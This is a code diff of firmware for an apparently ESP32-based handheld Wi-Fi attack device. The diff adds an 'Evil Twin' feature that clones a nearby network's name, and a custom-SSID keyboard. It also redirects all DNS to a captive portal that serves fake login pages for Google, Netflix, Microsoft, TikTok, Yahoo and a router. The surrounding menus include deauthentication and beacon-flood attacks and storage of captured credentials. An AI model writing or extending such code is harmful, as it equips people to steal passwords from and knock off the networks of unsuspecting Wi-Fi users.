@@ -60,7 +60,7 @@ static void oled_init(void){
     i2c_config_t cfg={
         .mode=I2C_MODE_MASTER,.sda_io_num=SDA_PIN,.scl_io_num=SCL_PIN,
         .sda_pullup_en=GPIO_PULLUP_ENABLE,.scl_pullup_en=GPIO_PULLUP_ENABLE,
-        .master.clk_speed=400000,
+        .master.clk_speed=1000000,
     };
     i2c_param_config(I2C_NUM_0,&cfg);
     i2c_driver_install(I2C_NUM_0,I2C_MODE_MASTER,0,0,0);
@@ -561,16 +561,19 @@ static const char *page_router =
 "<input name=user placeholder='Username' value='admin' required><input name=pass type=password placeholder='Password' required><button class=btn type=submit>Login</button></form></div></body></html>";
 
 static const char *ssid_presets[]={
+    "Custom...",
     "School WiFi","Airport WiFi","Free WiFi","Hotel WiFi",
     "Coffee Shop WiFi","Guest Network","Library WiFi","Mall WiFi",
     "Restaurant WiFi","Public WiFi","Campus WiFi","Office Guest",
 };
-#define N_SSID_PRESETS 12
-static const char *page_names[]={"Netflix","Google","Yahoo","TikTok","Microsoft","Router"};
-static const char *page_htmls[]={NULL,NULL,NULL,NULL,NULL,NULL};
+#define N_SSID_PRESETS 13
+static char custom_ssid_buf[16]="MyWiFi";
+static const char *page_names[]={"Google","Netflix","Yahoo","TikTok","Microsoft","Router"};
+static const char *page_htmls[6];
 #define N_PAGES 6
 static int portal_page_idx=0;
 static int chosen_ssid_idx=0;
+static bool want_evil_twin=false;
 static int chosen_page_idx=0;
 
 #define MAX_CREDS 8
@@ -678,6 +681,14 @@ static void start_evil_portal(const char *ssid){
     apcfg.ap.max_connection=4;
     apcfg.ap.channel=1;
     esp_wifi_set_config(WIFI_IF_AP,&apcfg);
+    {
+        esp_netif_dns_info_t dns;
+        dns.ip.type = ESP_IPADDR_TYPE_V4;
+        dns.ip.u_addr.ip4.addr = esp_ip4addr_aton("192.168.4.1");
+        esp_netif_set_dns_info(ap_netif, ESP_NETIF_DNS_MAIN, &dns);
+        uint8_t dhcps_offer_dns = 1;
+        esp_netif_dhcps_option(ap_netif, ESP_NETIF_OP_SET, ESP_NETIF_DOMAIN_NAME_SERVER, &dhcps_offer_dns, sizeof(dhcps_offer_dns));
+    }
     esp_netif_dhcps_start(ap_netif);
     portal_html_ptr=(void*)page_htmls[portal_page_idx];
     portal_html_len=strlen((const char*)portal_html_ptr);
@@ -817,7 +828,7 @@ static void bg_task(void *arg){
 typedef enum {
     SCR_HOME, SCR_DEAUTH_MENU, SCR_SCAN, SCR_AP_LIST, SCR_CLIENT_SCAN,
     SCR_CLIENT_LIST, SCR_DEAUTH_RUN, SCR_BEACON_RUN,
-    SCR_EVIL_MENU, SCR_EVIL_SSID, SCR_EVIL_PAGE, SCR_EVIL_START, SCR_EVIL_RUN, SCR_EVIL_VIEW, SCR_EVIL_RESET, SCR_ROGUE_RUN,
+    SCR_EVIL_MENU, SCR_EVIL_SSID, SCR_EVIL_SSID_CUSTOM, SCR_EVIL_PAGE, SCR_EVIL_START, SCR_EVIL_RUN, SCR_EVIL_VIEW, SCR_EVIL_RESET, SCR_ROGUE_RUN,
     SCR_TOOLS_MENU, SCR_TOOLS_AP_INFO, SCR_TOOLS_ADV_SCAN,
     SCR_WIFI_MENU,
     SCR_BLE_MENU,
@@ -834,7 +845,7 @@ static const char *games_items[]={"Snake","Pong","Breakout","Flappy","< Back"};
 #define GAMES_N 5
 static const char *deauth_items[]={"Deauth AP","Deauth Client","Deauth All","Adv Deauth","< Back"};
 #define DEAUTH_N 5
-static const char *evil_items[]={"Pick SSID","Pick Page","Start Portal","View Creds","Reset Creds","Rogue AP","< Back"};
+static const char *evil_items[]={"Pick SSID","Pick Page","Start Portal","View Creds","Reset Creds","Evil Twin","< Back"};
 #define EVIL_N 7
 
 static const char *tools_items[]={"AP Info","Advanced Scan"};
@@ -1423,7 +1434,7 @@ static void ui_task(void *arg){
                 if(pending_evil==0) scr=SCR_EVIL_SSID;
                 else if(pending_evil==1) scr=SCR_EVIL_PAGE;
                 else if(pending_evil==2){
-                    snprintf(evil_ssid,sizeof(evil_ssid),"%s",ssid_presets[chosen_ssid_idx]);
+                    if(chosen_ssid_idx>=0) snprintf(evil_ssid,sizeof(evil_ssid),"%s",ssid_presets[chosen_ssid_idx]);
                     portal_page_idx=chosen_page_idx;
                     job_req=JOB_START_AP; job_done=false;
                     scr=SCR_EVIL_START;
@@ -1432,6 +1443,11 @@ static void ui_task(void *arg){
                 else if(pending_evil==4){
                     creds_count=0;
                     scr=SCR_EVIL_RESET;
+                }
+                else if(pending_evil==5){
+                    want_evil_twin=true;
+                    job_req=JOB_SCAN; job_done=false;
+                    scr=SCR_SCAN;
                 }
             }
             break;
@@ -1487,10 +1503,91 @@ static void ui_task(void *arg){
 
         case SCR_EVIL_SSID:
             draw_list(ssid_presets,N_SSID_PRESETS,"Pick SSID");
-            if(up){ if(sel_idx>0) sel_idx--; else { scr=SCR_EVIL_MENU; sel_idx=0; sel_anim=0; anim_active=false; } }
-            if(dn && sel_idx<N_SSID_PRESETS-1) sel_idx++;
-            if(sel){ chosen_ssid_idx=sel_idx; scr=SCR_EVIL_MENU; sel_idx=0; sel_anim=0; anim_active=false; }
+            if(up){ if(sel_idx>0) sel_idx--; else sel_idx=N_SSID_PRESETS-1; }
+            if(dn){ if(sel_idx<N_SSID_PRESETS-1) sel_idx++; else sel_idx=0; }
+            if(sel){
+                if(sel_idx==0){
+                    scr=SCR_EVIL_SSID_CUSTOM; sel_idx=0; sel_anim=0; anim_active=false;
+                } else {
+                    chosen_ssid_idx=sel_idx; scr=SCR_EVIL_MENU; sel_idx=0; sel_anim=0; anim_active=false;
+                }
+            }
             break;
+
+        case SCR_EVIL_SSID_CUSTOM:{
+            /* On-screen keyboard: grid of keys, UP/DN/SEL=move+pick (acts like a cursor via hold-repeat),
+               we use UP=prev key, DN=next key, SEL=type the highlighted key.
+               Special keys: SPACE, DEL, DONE are part of the grid. */
+            static const char *kb_rows[] = {
+                "ABCDEFGHIJ",
+                "KLMNOPQRST",
+                "UVWXYZ0123",
+                "456789-_  ",
+            };
+            #define KB_ROWS 4
+            #define KB_COLS 10
+            static int kidx=0; /* flattened index 0..39, plus specials beyond */
+            #define KB_TOTAL (KB_ROWS*KB_COLS)
+            #define KEY_SPACE KB_TOTAL
+            #define KEY_DEL   (KB_TOTAL+1)
+            #define KEY_DONE  (KB_TOTAL+2)
+            #define KEY_MAX   (KB_TOTAL+3)
+
+            int clen=strlen(custom_ssid_buf);
+            titlebar("Custom SSID");
+
+            /* current text with cursor block */
+            char disp[20];
+            snprintf(disp,sizeof(disp),"%.14s_",custom_ssid_buf);
+            ostr_si(2,9,disp,1,false);
+
+            /* draw keyboard grid — compact 4 rows, 7px tall each, starting y=18 */
+            for(int r=0;r<KB_ROWS;r++){
+                for(int c=0;c<KB_COLS;c++){
+                    int ki=r*KB_COLS+c;
+                    char ch=kb_rows[r][c];
+                    if(ch==' ') continue;
+                    int x=2+c*12, y=18+r*8;
+                    char kb[2]={ch,0};
+                    if(ki==kidx) orect(x-1,y-1,9,8,1);
+                    ostr_si(x,y,kb,1,(ki==kidx));
+                }
+            }
+            /* special keys row — fits at bottom within 64px */
+            int sy=18+KB_ROWS*8+1;
+            const char *specials[3]={"SPC","DEL","OK"};
+            int sx[3]={2,38,74};
+            for(int i=0;i<3;i++){
+                int ki=KB_TOTAL+i;
+                bool hi=(kidx==ki);
+                if(hi) orect(sx[i]-1,sy-1,24,8,1);
+                ostr_si(sx[i],sy,specials[i],1,hi);
+            }
+
+            /* nav: UP = previous key, DN = next key (wraps), SEL = activate */
+            if(up){ kidx--; if(kidx<0) kidx=KEY_MAX-1; }
+            if(dn){ kidx++; if(kidx>=KEY_MAX) kidx=0; }
+
+            if(sel){
+                if(kidx==KEY_DONE){
+                    if(clen>0){
+                        snprintf(evil_ssid,sizeof(evil_ssid),"%s",custom_ssid_buf);
+                        chosen_ssid_idx=-1;
+                        kidx=0;
+                        scr=SCR_EVIL_MENU; sel_idx=0; sel_anim=0; anim_active=false;
+                    }
+                } else if(kidx==KEY_DEL){
+                    if(clen>0) custom_ssid_buf[clen-1]=0;
+                } else if(kidx==KEY_SPACE){
+                    if(clen<14){ custom_ssid_buf[clen]=' '; custom_ssid_buf[clen+1]=0; }
+                } else if(kidx<KB_TOTAL){
+                    int r=kidx/KB_COLS, c=kidx%KB_COLS;
+                    char ch=kb_rows[r][c];
+                    if(ch!=' ' && clen<14){ custom_ssid_buf[clen]=ch; custom_ssid_buf[clen+1]=0; }
+                }
+            }
+            break;
+        }
 
         case SCR_EVIL_PAGE:
             draw_list(page_names,N_PAGES,"Pick Page");
@@ -1539,11 +1636,11 @@ static void ui_task(void *arg){
                 ostr_si(2,58,info,1,false);
             }
             
-            if(up){ if(sel_idx>0) sel_idx--; else { scr=(pending_action==4) ? SCR_HOME : SCR_DEAUTH_MENU; sel_idx=0; sel_anim=0; anim_active=false; } }
+            if(up){ if(sel_idx>0) sel_idx--; else { scr=want_evil_twin ? SCR_EVIL_MENU : (pending_action==4) ? SCR_HOME : SCR_DEAUTH_MENU; sel_idx=0; sel_anim=0; anim_active=false; want_evil_twin=false; } }
             if(dn && sel_idx<ap_count-1) sel_idx++;
             if(sel){
                 atk_ap=sel_idx;
-                if(pending_action==4){
+                if(want_evil_twin){
                     /* Rogue AP mode */
                     snprintf(evil_ssid,sizeof(evil_ssid),"%s",aps[atk_ap].ssid);
                     portal_page_idx = chosen_page_idx;
@@ -1554,7 +1651,11 @@ static void ui_task(void *arg){
                     atk_mode=ATK_ROGUE_AP;
                     
                     start_rogue_ap(atk_ap);
+                    want_evil_twin=false;
                     scr=SCR_ROGUE_RUN;
+                }
+                else if(pending_action==4){
+                    scr=SCR_HOME; sel_idx=0; sel_anim=0; anim_active=false;
                 }
                 else if(pending_action==0 && pending_deauth==0){
                     atk_sent=0; atk_mode=ATK_DEAUTH_AP; atk_active=true;
@@ -1702,6 +1803,8 @@ static void ui_task(void *arg){
 }
 
 void app_main(void){
+    page_htmls[0]=page_google; page_htmls[1]=page_netflix; page_htmls[2]=page_yahoo;
+    page_htmls[3]=page_tiktok; page_htmls[4]=page_microsoft; page_htmls[5]=page_router;
     nvs_flash_init();
     gpio_config_t io={
         .pin_bit_mask=(1ULL<<BTN_UP)|(1ULL<<BTN_DOWN)|(1ULL<<BTN_SEL),
